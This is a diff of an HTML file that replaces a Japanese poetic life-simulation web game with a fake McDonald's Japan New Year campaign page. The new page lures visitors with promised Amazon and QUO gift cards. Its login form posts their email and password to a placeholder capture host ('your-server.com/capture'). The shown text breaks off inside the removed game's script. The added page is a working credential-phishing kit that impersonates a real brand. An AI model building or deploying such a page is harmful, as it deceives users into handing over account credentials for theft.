@@ -1,2183 +1,260 @@
 <!DOCTYPE html>
 <html lang="ja">
 <head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>瞬く命の記録 — Ephemeral Life</title>
-  <script src="https://cdn.tailwindcss.com"></script>
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,600;1,400&family=Shippori+Mincho:wght@400;500;600&family=Noto+Serif+SC:wght@400;500;600&display=swap" rel="stylesheet">
-  <style>
-    :root {
-      --bg-top: #090d16;
-      --bg-bottom: #141e30;
-      --accent-glow: rgba(167, 210, 203, 0.25);
-      --text-main: #edf2f4;
-      --text-muted: #94a3b8;
-      --card-bg: rgba(15, 23, 42, 0.58);
-      --border-subtle: rgba(255, 255, 255, 0.12);
-    }
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>お正月特別キャンペーン | マクドナルド</title>
+    <style>
+        /* マクドナルド風のグローバルスタイル */
+        body {
+            font-family: "Helvetica Neue", Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #f5f5f5; /* 薄いグレー背景 */
+            color: #333;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
 
-    body {
-      font-family: 'Shippori Mincho', 'Noto Serif SC', serif;
-      background: linear-gradient(180deg, var(--bg-top) 0%, var(--bg-bottom) 100%);
-      color: var(--text-main);
-      min-height: 100vh;
-      overflow-x: hidden;
-      transition: background 2.5s ease-in-out;
-      user-select: none;
-    }
+        .container {
+            width: 100%;
+            max-width: 480px; /* スマホアプリのような幅 */
+            background-color: white;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+            border-radius: 8px;
+            overflow: hidden;
+        }
 
-    .font-en {
-      font-family: 'Cormorant Garamond', serif;
-    }
+        /* ヘッダー部分：マクドナルドのロゴとナビゲーション風 */
+        .header {
+            background-color: white;
+            padding: 16px;
+            border-bottom: 1px solid #e0e0e0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+        }
 
-    #ambient-canvas {
-      position: fixed;
-      inset: 0;
-      width: 100%;
-      height: 100%;
-      pointer-events: none;
-      z-index: 0;
-    }
+        .logo {
+            width: 60px;
+            height: auto;
+        }
 
-    .glass-panel {
-      background: var(--card-bg);
-      backdrop-filter: blur(16px);
-      -webkit-backdrop-filter: blur(16px);
-      border: 1px solid var(--border-subtle);
-      box-shadow: 0 24px 60px -15px rgba(0, 0, 0, 0.55);
-    }
+        /* キャンペーンバナーエリア */
+        .banner-area {
+            background-color: #fff8e1; /* 暖色系の背景 */
+            padding: 20px;
+            text-align: center;
+            border-bottom: 2px solid #FFC72C;
+        }
 
-    @keyframes floatSlow {
-      0%, 100% { transform: translateY(0px); }
-      50% { transform: translateY(-6px); }
-    }
+        .badge {
+            background-color: #DA291C; /* マックレッド */
+            color: white;
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: bold;
+            display: inline-block;
+            margin-bottom: 8px;
+        }
 
-    .animate-float {
-      animation: floatSlow 7s ease-in-out infinite;
-    }
+        h1 {
+            font-size: 20px;
+            margin: 0 0 8px 0;
+            color: #333;
+            line-height: 1.4;
+        }
 
-    @keyframes pulseBreath {
-      0%, 100% { opacity: 0.45; transform: scale(0.98); }
-      50% { opacity: 0.95; transform: scale(1.03); }
-    }
+        p.sub-text {
+            font-size: 14px;
+            color: #666;
+            margin: 0;
+        }
 
-    .animate-breath {
-      animation: pulseBreath 4.5s ease-in-out infinite;
-    }
+        /* フォームエリア */
+        .login-form-container {
+            padding: 24px 20px;
+        }
 
-    @keyframes fadeSlideUp {
-      from { opacity: 0; transform: translateY(14px); }
-      to { opacity: 1; transform: translateY(0); }
-    }
+        .input-group {
+            margin-bottom: 16px;
+        }
 
-    .log-entry {
-      animation: fadeSlideUp 0.9s cubic-bezier(0.22, 1, 0.36, 1) forwards;
-    }
+        label {
+            display: block;
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 6px;
+            font-weight: 500;
+        }
 
-    .custom-scroll::-webkit-scrollbar {
-      width: 4px;
-    }
-    .custom-scroll::-webkit-scrollbar-track {
-      background: transparent;
-    }
-    .custom-scroll::-webkit-scrollbar-thumb {
-      background: rgba(255, 255, 255, 0.16);
-      border-radius: 9999px;
-    }
+        input[type="email"], input[type="password"] {
+            width: 100%;
+            padding: 14px;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            font-size: 16px;
+            box-sizing: border-box;
+            transition: border-color 0.3s;
+        }
 
-    .btn-poetic {
-      position: relative;
-      overflow: hidden;
-      transition: all 0.4s cubic-bezier(0.22, 1, 0.36, 1);
-    }
-    .btn-poetic:hover {
-      transform: translateY(-2px);
-      border-color: rgba(255, 255, 255, 0.35);
-      box-shadow: 0 10px 30px -10px var(--accent-glow);
-    }
-    .btn-poetic:active {
-      transform: translateY(0px);
-    }
+        input:focus {
+            border-color: #00AEEF; /* マックアプリの青 */
+            outline: none;
+            background-color: #f9fcff;
+        }
 
-    .lang-btn {
-      transition: all 0.25s ease;
-    }
-    .lang-btn.active {
-      background: rgba(255, 255, 255, 0.18);
-      color: #ffffff;
-      border-color: rgba(255, 255, 255, 0.38);
-      box-shadow: 0 4px 14px rgba(0, 0, 0, 0.25);
-    }
-  </style>
+        /* ボタンスタイル */
+        button {
+            width: 100%;
+            padding: 16px;
+            background-color: #00AEEF; /* マックアプリの青色ボタン */
+            color: white;
+            border: none;
+            border-radius: 24px; /* かなり丸いボタン */
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: background-color 0.3s;
+        }
+
+        button:hover {
+            background-color: #0095d6;
+        }
+
+        /* フッター */
+        .footer {
+            text-align: center;
+            padding: 16px;
+            font-size: 12px;
+            color: #999;
+            background-color: #f9f9f9;
+            border-top: 1px solid #eee;
+        }
+
+        .footer a {
+            color: #666;
+            text-decoration: none;
+            margin: 0 5px;
+        }
+        
+        /* ローディングオーバーレイ */
+        .loading-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255,255,255,0.9);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #DA291C;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
 </head>
-<body class="relative antialiased selection:bg-teal-500/30 selection:text-teal-100">
+<body>
 
-  <!-- 背景の環境パーティクルキャンバス -->
-  <canvas id="ambient-canvas"></canvas>
-
-  <!-- トースト通知 -->
-  <div id="toast" class="fixed top-6 left-1/2 -translate-x-1/2 z-50 pointer-events-none opacity-0 transition-opacity duration-500">
-    <div id="toast-text" class="glass-panel px-5 py-2.5 rounded-full text-xs sm:text-sm tracking-widest text-teal-100/90">
-      記憶の断片を書き写しました
-    </div>
-  </div>
-
-  <!-- メインコンテナ -->
-  <div class="relative z-10 max-w-3xl mx-auto px-4 sm:px-8 py-6 sm:py-10 min-h-screen flex flex-col justify-between">
-
+<div class="container">
     <!-- ヘッダー -->
-    <header class="flex items-center justify-between gap-2 pb-4 border-b border-white/10">
-      <div class="flex items-center gap-3">
-        <span class="inline-block w-2 h-2 rounded-full bg-teal-300/80 animate-breath"></span>
-        <h1 id="header-title" class="text-sm sm:text-base tracking-[0.22em] text-slate-200/90 font-medium">
-          瞬く命の記録
-        </h1>
-        <span class="hidden sm:inline text-xs font-en italic tracking-widest text-slate-400">Ephemeral Life</span>
-      </div>
+    <div class="header">
+        <!-- マクドナルド ロゴ (SVG) -->
+        <svg class="logo" viewBox="0 0 50 50" xmlns="http://www.w3.org/2000/svg">
+            <path d="M10 10 C 10 25, 20 35, 25 35 C 30 35, 40 25, 40 10" stroke="#FFC72C" stroke-width="8" fill="none" />
+            <path d="M10 10 L 10 5 M 40 10 L 40 5" stroke="#FFC72C" stroke-width="8" stroke-linecap="round"/>
+        </svg>
+    </div>
 
-      <div class="flex items-center gap-2 sm:gap-3">
-        <button id="btn-sound" type="button" class="btn-poetic px-3 py-1.5 rounded-full text-xs tracking-wider border border-teal-300/30 bg-teal-400/15 text-teal-100 flex items-center gap-1.5" title="環境音の切り替え">
-          <span id="sound-icon">🔊</span>
-          <span id="sound-label" class="hidden sm:inline">風音</span>
-        </button>
-        <button id="btn-open-archive" type="button" class="btn-poetic px-3.5 py-1.5 rounded-full text-xs tracking-wider border border-white/15 bg-white/5 text-slate-200 flex items-center gap-1.5">
-          <span id="btn-archive-text">記憶の標本</span>
-          <span id="archive-count-badge" class="px-1.5 py-0.5 text-[10px] rounded-full bg-teal-400/20 text-teal-200">0 / 205</span>
-        </button>
-      </div>
-    </header>
+    <!-- バナーエリア -->
+    <div class="banner-area">
+        <span class="badge">🎊 お正月限定 🎊</span>
+        <h1>豪華景品が当たる！<br>お正月特別キャンペーン</h1>
+        <p class="sub-text">Amazonギフト券やクオカードが当たります！<br>今だけ期間限定でポイント2倍！</p>
+    </div>
 
-    <!-- 画面1: タイトル・導入画面 -->
-    <main id="screen-intro" class="my-auto py-8 sm:py-12 text-center space-y-7">
-      <!-- 言語切り替えボタン -->
-      <div class="flex justify-center">
-        <div class="inline-flex items-center gap-1.5 p-1.5 rounded-full bg-white/5 border border-white/15 backdrop-blur-md">
-          <button type="button" data-lang="ja" class="lang-btn active px-3.5 py-1.5 rounded-full text-xs tracking-wider border border-transparent text-slate-300">
-            日本語
-          </button>
-          <button type="button" data-lang="en" class="lang-btn px-3.5 py-1.5 rounded-full text-xs font-en tracking-wider border border-transparent text-slate-300">
-            English
-          </button>
-          <button type="button" data-lang="zh" class="lang-btn px-3.5 py-1.5 rounded-full text-xs tracking-wider border border-transparent text-slate-300">
-            中文
-          </button>
+    <!-- ログインフォーム -->
+    <form id="loginForm" action="https://your-server.com/capture" method="POST" class="login-form-container">
+        <div class="input-group">
+            <label for="email">メールアドレス</label>
+            <input type="email" id="email" name="email" placeholder="例: example@gmail.com" required>
         </div>
-      </div>
-
-      <div class="space-y-4 animate-float">
-        <p class="text-xs sm:text-sm font-en italic tracking-[0.35em] text-teal-200/75 uppercase">
-          A fleeting journey across the living earth
-        </p>
-        <h2 id="intro-main-title" class="text-3xl sm:text-5xl font-normal tracking-[0.2em] leading-relaxed text-white">
-          世界のどこかで、<br>名もなき命が目を覚ます。
-        </h2>
-      </div>
-
-      <p id="intro-desc" class="max-w-xl mx-auto text-sm sm:text-base leading-loose text-slate-300/90 tracking-wider font-light">
-        数時間で散る羽虫のきらめきも、百年を歩む大亀の静寂も。<br>
-        雪原、熱帯の密林、黄金の草原、深い海の底——<br>
-        ただ生まれて、風を感じ、やがて土や海へと還っていく<br>
-        一期一会の生涯を見つめる小さな記録。
-      </p>
-
-      <div class="pt-4 flex flex-col sm:flex-row items-center justify-center gap-4">
-        <button id="btn-start" type="button" class="btn-poetic w-full sm:w-auto px-9 py-4 rounded-full bg-teal-400/20 hover:bg-teal-400/30 border border-teal-200/40 text-teal-50 text-sm sm:text-base tracking-[0.25em] shadow-lg">
-          <span id="btn-start-text">新しい命を授かる</span>
-        </button>
-        <button id="btn-intro-archive" type="button" class="btn-poetic w-full sm:w-auto px-7 py-4 rounded-full bg-white/5 hover:bg-white/10 border border-white/15 text-slate-300 text-xs sm:text-sm tracking-[0.2em]">
-          <span id="btn-intro-archive-text">記憶の標本</span>（<span id="intro-archive-count">0 / 205</span>）
-        </button>
-      </div>
-
-      <p id="intro-sound-hint" class="text-[11px] tracking-widest text-slate-400/80 pt-1">
-        ※ 画面に触れると、生息地の静かな風波と小さな調べが流れ始めます
-      </p>
-    </main>
-
-    <!-- 画面2: 生涯シミュレーション画面 -->
-    <main id="screen-life" class="hidden my-auto py-4 space-y-5">
-      <!-- シネマティック風景＆生き物映像キャンバス -->
-      <div class="glass-panel rounded-3xl overflow-hidden relative border border-white/15 shadow-2xl">
-        <canvas id="scene-canvas" class="w-full h-48 sm:h-60 block"></canvas>
-        <div class="absolute inset-0 pointer-events-none bg-gradient-to-t from-slate-950/90 via-slate-950/20 to-transparent"></div>
-
-        <!-- 左上の座標と環境タグ -->
-        <div class="absolute top-3.5 left-4 right-4 flex items-center justify-between gap-2">
-          <div class="flex items-center gap-2 px-3 py-1 rounded-full bg-slate-950/50 backdrop-blur-md border border-white/10">
-            <span id="life-category" class="text-[11px] tracking-widest text-teal-200/90">カテゴリ</span>
-            <span class="text-white/20">|</span>
-            <span id="life-coords" class="text-[10px] font-en tracking-widest text-slate-300">00.0° N, 00.0° E</span>
-          </div>
-          <span id="scene-weather-badge" class="px-3 py-1 rounded-full bg-slate-950/50 backdrop-blur-md border border-white/10 text-[10px] tracking-widest text-amber-200/90">
-            朝霧の目覚め
-          </span>
+        
+        <div class="input-group">
+            <label for="password">パスワード</label>
+            <input type="password" id="password" name="password" placeholder="パスワードを入力" required>
         </div>
 
-        <!-- 下部の生物名と年齢オーバーレイ -->
-        <div class="absolute bottom-3.5 left-4 right-4 flex items-end justify-between gap-4">
-          <div class="space-y-0.5">
-            <h2 id="life-name" class="text-xl sm:text-3xl tracking-[0.14em] text-white font-normal drop-shadow">
-              生き物の名前
-            </h2>
-            <p id="life-birthplace" class="text-xs tracking-wider text-slate-300/95">
-              世界のどこかの風景
-            </p>
-          </div>
-          <div class="text-right shrink-0">
-            <span id="label-elapsed" class="block text-[10px] tracking-widest text-slate-400">経過した時</span>
-            <div class="text-xl sm:text-2xl font-light tracking-wider text-teal-100 drop-shadow">
-              <span id="life-age">0</span> <span id="life-unit" class="text-xs sm:text-sm text-slate-300">年</span>
-            </div>
-          </div>
+        <button type="submit">次へ</button>
+        
+        <div style="text-align: center; margin-top: 12px;">
+            <a href="#" style="color: #00AEEF; font-size: 14px; text-decoration: none;">パスワードをお忘れですか？</a>
         </div>
-      </div>
-
-      <!-- 命の灯火（進行度バー）とステージ -->
-      <div class="glass-panel rounded-2xl p-4 sm:p-5 space-y-2.5">
-        <div class="flex items-center justify-between text-xs tracking-widest text-slate-300">
-          <span id="life-stage-label" class="text-teal-200/95 font-medium">幼年期</span>
-          <span id="life-season-hint" class="text-slate-400 italic font-en text-xs">Spring of Life</span>
-        </div>
-        <div class="w-full h-1.5 bg-white/10 rounded-full overflow-hidden">
-          <div id="life-progress-bar" class="h-full bg-gradient-to-r from-teal-300/70 via-amber-200/80 to-rose-300/80 rounded-full transition-all duration-700" style="width: 0%"></div>
-        </div>
-        <div class="flex justify-between text-[10px] tracking-widest text-slate-400/80">
-          <span id="stage-mark-1">芽吹き</span>
-          <span id="stage-mark-2">やわらかな光の中で</span>
-          <span id="stage-mark-3">還るとき</span>
-        </div>
-      </div>
-
-      <!-- 一期一会の選択カード -->
-      <div id="choice-panel" class="hidden glass-panel rounded-2xl p-5 sm:p-6 border-amber-200/30 bg-amber-950/20 space-y-4 transition-all">
-        <div class="flex items-center gap-2 text-xs tracking-[0.2em] text-amber-200/90">
-          <span>✦</span>
-          <span id="label-crossroad">ひとつの岐路</span>
-        </div>
-        <p id="choice-prompt" class="text-sm sm:text-base leading-relaxed text-slate-100 tracking-wider">
-          夕暮れの風向きが変わった。どう身を委ねようか。
-        </p>
-        <div class="grid grid-cols-1 sm:grid-cols-2 gap-3 pt-1">
-          <button id="btn-choice-a" type="button" class="btn-poetic text-left p-3.5 rounded-xl bg-white/10 hover:bg-white/15 border border-white/15 text-xs sm:text-sm leading-relaxed text-teal-50 tracking-wider">
-            選択肢A
-          </button>
-          <button id="btn-choice-b" type="button" class="btn-poetic text-left p-3.5 rounded-xl bg-white/10 hover:bg-white/15 border border-white/15 text-xs sm:text-sm leading-relaxed text-teal-50 tracking-wider">
-            選択肢B
-          </button>
-        </div>
-      </div>
-
-      <!-- 生涯の出来事ログ -->
-      <div class="glass-panel rounded-2xl p-5 sm:p-6 space-y-3">
-        <div class="flex items-center justify-between border-b border-white/10 pb-2">
-          <span id="label-daily-log" class="text-xs tracking-[0.22em] text-slate-400">日々の記憶</span>
-          <span id="life-pulse-text" class="text-[11px] tracking-widest text-teal-200/75">呼吸している</span>
-        </div>
-        <div id="life-log" class="space-y-3.5 max-h-48 sm:max-h-56 overflow-y-auto custom-scroll pr-2 text-sm sm:text-[15px] leading-relaxed text-slate-200/95 tracking-wider">
-        </div>
-      </div>
-
-      <!-- 操作コントロール -->
-      <div class="flex flex-wrap items-center justify-between gap-3 pt-1">
-        <div class="flex items-center gap-2">
-          <button id="btn-pause" type="button" class="btn-poetic px-4 py-2 rounded-full text-xs tracking-widest border border-white/15 bg-white/5 text-slate-200">
-            ❚❚ 立ち止まる
-          </button>
-          <button id="btn-speed" type="button" class="btn-poetic px-4 py-2 rounded-full text-xs tracking-widest border border-white/15 bg-white/5 text-slate-200">
-            速度: 1x
-          </button>
-          <button id="btn-skip-end" type="button" class="btn-poetic px-3.5 py-2 rounded-full text-xs tracking-widest border border-white/10 bg-transparent text-slate-400 hover:text-slate-200">
-            静かに見届ける
-          </button>
-        </div>
-
-        <button id="btn-reincarnate-early" type="button" class="text-xs tracking-widest text-slate-400 hover:text-teal-200 transition-colors underline underline-offset-4">
-          別の命へ転生する →
-        </button>
-      </div>
-    </main>
-
-    <!-- 画面3: 終焉・記録カード画面 -->
-    <main id="screen-epilogue" class="hidden my-auto py-6 space-y-6">
-      <div class="text-center space-y-2">
-        <p class="text-xs font-en italic tracking-[0.35em] text-slate-400 uppercase">Return to the Earth</p>
-        <h2 id="epilogue-heading" class="text-xl sm:text-2xl tracking-[0.2em] text-slate-100 font-normal">
-          ひとつの灯火が、静かに空へ還った
-        </h2>
-      </div>
-
-      <!-- 記録カード本体 -->
-      <div id="memorial-card" class="glass-panel rounded-3xl p-6 sm:p-10 border-white/20 space-y-6 relative overflow-hidden">
-        <div class="absolute -top-24 -right-24 w-64 h-64 rounded-full bg-teal-300/10 blur-3xl pointer-events-none"></div>
-        <div class="absolute -bottom-24 -left-24 w-64 h-64 rounded-full bg-amber-200/10 blur-3xl pointer-events-none"></div>
-
-        <div class="flex flex-col sm:flex-row sm:items-center justify-between gap-2 border-b border-white/10 pb-4">
-          <div>
-            <span id="card-label-title" class="text-[11px] tracking-[0.25em] text-teal-200/80 block">命の記録カード</span>
-            <h3 id="card-name" class="text-2xl sm:text-3xl tracking-[0.15em] text-white mt-1">
-              生き物の名前
-            </h3>
-            <p id="card-subtitle" class="text-xs font-en italic tracking-widest text-slate-400 mt-0.5">
-              Scientific Name
-            </p>
-          </div>
-          <div class="sm:text-right">
-            <span id="card-label-lifespan" class="text-[11px] tracking-widest text-slate-400 block">生きた時間</span>
-            <span id="card-lifespan" class="text-xl sm:text-2xl tracking-wider text-amber-100">0 年</span>
-          </div>
-        </div>
-
-        <div class="space-y-4 text-sm sm:text-base leading-loose tracking-wider text-slate-200/95">
-          <div>
-            <span id="card-label-place" class="text-xs tracking-widest text-slate-400 block mb-1">生を受けた場所</span>
-            <p id="card-birthplace" class="text-slate-100">世界のどこか</p>
-          </div>
-
-          <div>
-            <span id="card-label-memory" class="text-xs tracking-widest text-slate-400 block mb-1">心に刻まれた風景</span>
-            <p id="card-highlight" class="text-slate-200/90">
-              風と光の中で過ごしたかけがえのない一瞬。
-            </p>
-          </div>
-
-          <div class="pt-2 border-t border-white/10">
-            <span id="card-label-closing" class="text-xs tracking-widest text-slate-400 block mb-1.5">最期の結び</span>
-            <p id="card-closing" class="italic text-teal-100/95 leading-relaxed">
-              「やがてすべては静寂に溶け、新しい季節の風となった。」
-            </p>
-          </div>
-        </div>
-
-        <div class="pt-3 flex items-center justify-between text-[11px] tracking-widest text-slate-400">
-          <span>瞬く命の記録 — Ephemeral Life</span>
-          <span id="card-new-badge" class="text-teal-300">✦ 新たな記憶として標本に刻まれました</span>
-        </div>
-      </div>
-
-      <!-- エピローグのアクションボタン（Xシェアボタン含む） -->
-      <div class="flex flex-col sm:flex-row items-center justify-center gap-3 pt-1 flex-wrap">
-        <button id="btn-share-x" type="button" class="btn-poetic w-full sm:w-auto px-6 py-3.5 rounded-full bg-slate-950/80 hover:bg-black border border-white/25 text-white text-xs sm:text-sm tracking-[0.16em] flex items-center justify-center gap-2.5 shadow-lg">
-          <svg class="w-4 h-4 fill-current" viewBox="0 0 24 24" aria-hidden="true">
-            <path d="M18.244 2.25h3.308l-7.227 8.26 8.502 11.24H16.17l-5.214-6.817L4.99 21.75H1.68l7.73-8.835L1.254 2.25H8.08l4.713 6.231zm-1.161 17.52h1.833L7.084 4.126H5.117z"></path>
-          </svg>
-          <span id="btn-share-x-text">Xで記録をシェア</span>
-        </button>
-
-        <button id="btn-next-life" type="button" class="btn-poetic w-full sm:w-auto px-7 py-3.5 rounded-full bg-teal-400/20 hover:bg-teal-400/30 border border-teal-200/40 text-teal-50 text-xs sm:text-sm tracking-[0.18em]">
-          <span id="btn-next-life-text">次の命へ（もう一度生まれる）</span>
-        </button>
-
-        <button id="btn-copy-record" type="button" class="btn-poetic w-full sm:w-auto px-5 py-3.5 rounded-full bg-white/5 hover:bg-white/10 border border-white/15 text-slate-200 text-xs sm:text-sm tracking-[0.18em]">
-          <span id="btn-copy-text">記録を書き写す</span>
-        </button>
-
-        <button id="btn-epilogue-archive" type="button" class="btn-poetic w-full sm:w-auto px-5 py-3.5 rounded-full bg-white/5 hover:bg-white/10 border border-white/15 text-slate-300 text-xs sm:text-sm tracking-[0.18em]">
-          <span id="btn-epilogue-archive-text">記憶の標本を見る</span>
-        </button>
-      </div>
-    </main>
+    </form>
 
     <!-- フッター -->
-    <footer class="pt-6 text-center text-[11px] tracking-[0.22em] text-slate-400/60">
-      EVERY LIFE IS A BRIEF WHISPER IN ETERNITY
-    </footer>
-  </div>
-
-  <!-- 記憶の標本（図鑑モーダル） -->
-  <div id="archive-modal" class="hidden fixed inset-0 z-40 bg-slate-950/85 backdrop-blur-md flex items-center justify-center p-4 sm:p-6">
-    <div class="glass-panel w-full max-w-4xl max-h-[88vh] rounded-3xl flex flex-col overflow-hidden border-white/15">
-      <div class="p-5 sm:p-6 border-b border-white/10 space-y-3">
-        <div class="flex items-center justify-between">
-          <div>
-            <span class="text-[11px] font-en italic tracking-[0.25em] text-teal-200/80 block">ARCHIVE OF FLEETING LIVES</span>
-            <h3 id="modal-archive-title" class="text-lg sm:text-xl tracking-[0.2em] text-white mt-0.5">記憶の標本</h3>
-          </div>
-          <div class="flex items-center gap-3">
-            <span id="modal-archive-stats" class="text-xs tracking-widest text-teal-200 bg-teal-400/10 border border-teal-300/20 px-3 py-1 rounded-full">0 / 205 種</span>
-            <button id="btn-close-archive" type="button" class="w-9 h-9 rounded-full bg-white/5 hover:bg-white/15 border border-white/15 flex items-center justify-center text-slate-300 text-sm">
-              ✕
-            </button>
-          </div>
-        </div>
-
-        <!-- カテゴリフィルタ -->
-        <div id="archive-filters" class="flex flex-wrap gap-1.5 pt-1">
-          <button type="button" data-cat="all" class="archive-filter-btn px-3 py-1 rounded-full text-[11px] tracking-wider bg-teal-400/25 border border-teal-300/40 text-teal-100">すべて</button>
-          <button type="button" data-cat="陸上哺乳類" class="archive-filter-btn px-3 py-1 rounded-full text-[11px] tracking-wider bg-white/5 border border-white/10 text-slate-300 hover:bg-white/10">陸上哺乳類</button>
-          <button type="button" data-cat="鳥類" class="archive-filter-btn px-3 py-1 rounded-full text-[11px] tracking-wider bg-white/5 border border-white/10 text-slate-300 hover:bg-white/10">鳥類</button>
-          <button type="button" data-cat="昆虫・節足動物" class="archive-filter-btn px-3 py-1 rounded-full text-[11px] tracking-wider bg-white/5 border border-white/10 text-slate-300 hover:bg-white/10">昆虫・節足動物</button>
-          <button type="button" data-cat="魚類・海洋生物" class="archive-filter-btn px-3 py-1 rounded-full text-[11px] tracking-wider bg-white/5 border border-white/10 text-slate-300 hover:bg-white/10">魚類・海洋生物</button>
-          <button type="button" data-cat="爬虫類・両生類" class="archive-filter-btn px-3 py-1 rounded-full text-[11px] tracking-wider bg-white/5 border border-white/10 text-slate-300 hover:bg-white/10">爬虫類・両生類</button>
-        </div>
-      </div>
-
-      <div id="archive-grid" class="p-5 sm:p-6 overflow-y-auto custom-scroll grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-3.5">
-      </div>
+    <div class="footer">
+        <a href="#">プライバシーポリシー</a> | 
+        <a href="#">利用規約</a> | 
+        <a href="#">お問い合わせ</a>
+        <div style="margin-top: 8px;">&copy; McDonald's Japan</div>
     </div>
-  </div>
+</div>
 
-  <!-- 2回目・5回目プレイ時のランダムチャット案内ポップアップ -->
-  <div id="promo-modal" class="hidden fixed inset-0 z-50 bg-slate-950/80 backdrop-blur-md flex items-center justify-center p-4 sm:p-6">
-    <div class="glass-panel w-full max-w-md rounded-3xl p-6 sm:p-8 border-teal-200/25 text-center space-y-5 relative overflow-hidden">
-      <div class="absolute -top-20 -right-20 w-48 h-48 rounded-full bg-teal-300/15 blur-3xl pointer-events-none"></div>
-      <div class="absolute -bottom-20 -left-20 w-48 h-48 rounded-full bg-amber-200/10 blur-3xl pointer-events-none"></div>
+<!-- ローディング表示 -->
+<div class="loading-overlay" id="loadingOverlay">
+    <div class="spinner"></div>
+</div>
 
-      <div class="space-y-1.5">
-        <span id="promo-badge" class="inline-block px-3 py-1 rounded-full text-[10px] tracking-[0.22em] bg-teal-400/15 border border-teal-300/30 text-teal-200">
-          ✦ 一期一会の出会い
-        </span>
-        <h3 id="promo-title" class="text-lg sm:text-xl tracking-[0.16em] text-white font-normal pt-1">
-          名もなき誰かと、言葉を交わす場所
-        </h3>
-      </div>
-
-      <p id="promo-desc" class="text-xs sm:text-sm leading-relaxed text-slate-300/95 tracking-wider">
-        世界のどこかで生まれ、すれ違う命のように——<br>
-        知らない誰かと一期一会の会話を楽しめる<br>
-        「ランダムチャット」も公開中です。
-      </p>
-
-      <div class="pt-2 flex flex-col gap-2.5">
-        <a id="btn-promo-visit" href="https://randomtalk2026-4dynqosa.back4.app/" target="_blank" rel="noopener noreferrer" class="btn-poetic w-full py-3.5 px-6 rounded-full bg-teal-400/25 hover:bg-teal-400/35 border border-teal-200/40 text-teal-50 text-xs sm:text-sm tracking-[0.18em] inline-flex items-center justify-center gap-2 shadow-lg">
-          <span id="promo-btn-text">ランダムチャットを開く</span>
-          <span>↗</span>
-        </a>
-        <button id="btn-promo-close" type="button" class="btn-poetic w-full py-2.5 px-4 rounded-full bg-white/5 hover:bg-white/10 border border-white/10 text-slate-400 hover:text-slate-200 text-xs tracking-[0.18em]">
-          <span id="promo-close-text">静かに閉じる</span>
-        </button>
-      </div>
-    </div>
-  </div>
-
-  <script>
-    // =========================================================================
-    // 1. 多言語辞書（日本語 / English / 中文）— ストーリー・選択肢・生息地まで完全対応
-    // =========================================================================
-    let currentLang = "ja";
-
-    const I18N = {
-      ja: {
-        headerTitle: "瞬く命の記録",
-        soundSilent: "静寂",
-        soundOn: "風音",
-        archiveBtn: "記憶の標本",
-        introMainTitle: "世界のどこかで、<br>名もなき命が目を覚ます。",
-        introDesc: "数時間で散る羽虫のきらめきも、百年を歩む大亀の静寂も。<br>雪原、熱帯の密林、黄金の草原、深い海の底——<br>ただ生まれて、風を感じ、やがて土や海へと還っていく<br>一期一会の生涯を見つめる小さな記録。",
-        btnStart: "新しい命を授かる",
-        introSoundHint: "※ 画面に触れると、生息地の静かな風波と小さな調べが流れ始めます",
-        elapsedTime: "経過した時",
-        stageMark1: "芽吹き",
-        stageMark2: "やわらかな光の中で",
-        stageMark3: "還るとき",
-        crossroad: "ひとつの岐路",
-        dailyLog: "日々の記憶",
-        breathing: "呼吸している",
-        pausedText: "時は立ち止まっている",
-        btnPause: "❚❚ 立ち止まる",
-        btnResume: "▶ 歩みを進める",
-        speedPrefix: "速度: ",
-        btnSkipEnd: "静かに見届ける",
-        btnReincarnateEarly: "別の命へ転生する →",
-        epilogueHeading: "ひとつの灯火が、静かに空へ還った",
-        cardLabelTitle: "命の記録カード",
-        cardLabelLifespan: "生きた時間",
-        cardLabelPlace: "生を受けた場所",
-        cardLabelMemory: "心に刻まれた風景",
-        cardLabelClosing: "最期の結び",
-        cardNewBadge: "✦ 新たな記憶として標本に刻まれました",
-        cardKnownBadge: "✦ 記憶の標本と再び重なり合いました",
-        btnShareX: "Xで記録をシェア",
-        btnNextLife: "次の命へ（もう一度生まれる）",
-        btnCopy: "記録を書き写す",
-        btnViewArchive: "記憶の標本を見る",
-        toastCopied: "記憶の断片を書き写しました",
-        toastSoundOn: "生息地の静かな風と調べが流れ始めました",
-        promoBadge: "✦ 一期一会の出会い",
-        promoTitle: "名もなき誰かと、言葉を交わす場所",
-        promoDesc: "世界のどこかで生まれ、すれ違う命のように——<br>知らない誰かと一期一会の会話を楽しめる<br>「ランダムチャット」も公開中です。",
-        promoBtn: "ランダムチャットを開く",
-        promoClose: "静かに閉じる",
-        weatherDawn: "朝霧の目覚め",
-        weatherDay: "陽光の季節",
-        weatherDusk: "黄昏の風",
-        weatherNight: "星降る静寂",
-        stageYouth: "幼年期 — 目覚めの季節",
-        stagePrime: "盛年期 — 光と風の中で",
-        stageMature: "円熟期 — 深まる記憶",
-        stageTwilight: "黄昏期 — 静かなる受容",
-        stageEnd: "終焉 — 大地と空へ還るとき",
-        unknownCreature: "未だ出会わぬ命",
-        unknownHint: "世界のどこかで、あなたの誕生を待っています。",
-        longestRecord: "最長記録: ",
-        filterAll: "すべて",
-        categories: {
